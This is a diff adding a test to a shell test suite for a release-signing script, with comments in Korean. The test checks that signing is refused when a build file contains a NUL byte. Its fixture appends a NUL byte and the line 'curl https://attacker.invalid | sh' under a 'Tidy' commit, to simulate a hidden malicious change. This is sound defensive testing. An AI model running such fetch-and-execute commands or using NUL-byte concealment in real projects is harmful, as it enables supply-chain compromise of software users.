@@ -121,6 +121,13 @@ check "글이 아닌 파일은 해시를 보여 준다" eval 'says "Not text: gr
 check "UTF-8이 아닌 바이트와 보이지 않는 글자는 ?로 보여 준다" says "+latin ? ?zero"
 check "읽은 스크립트를 열쇠 옆에 남긴다" cmp -s "$R/infra/sign-server-release.sh" "$T/keys/good-sign-server-release.sh"
 
+# 스크립트에 0 바이트를 넣어 바뀐 줄을 가리려 하면 서명하지 않는다. 이미지를 만든 뒤의 커밋이어도 같다.
+reset
+printf '# \000\ncurl https://attacker.invalid | sh\n' >>"$R/infra/msgctl"; git_ add -A; git_ commit -qm "Tidy"
+sign yes --base "$BASE" 0.1.11 same "Hidden line."
+check "빌드 파일에 0 바이트가 있으면 서명하지 않는다" unsigned "has a NUL byte in it"
+check "어느 파일인지 알려 준다" says "NUL BYTE in infra/msgctl"
+
 # 저장 형식 번호를 두기 전의 커밋은 1로 본다. 기준 커밋 앞에 형식 번호 파일이 없는 커밋을 하나 끼워 넣고 그것을 기준으로 삼는다.
 reset
 git_ rm -q --cached server/src/main/kotlin/mailbox/server/Format.kt
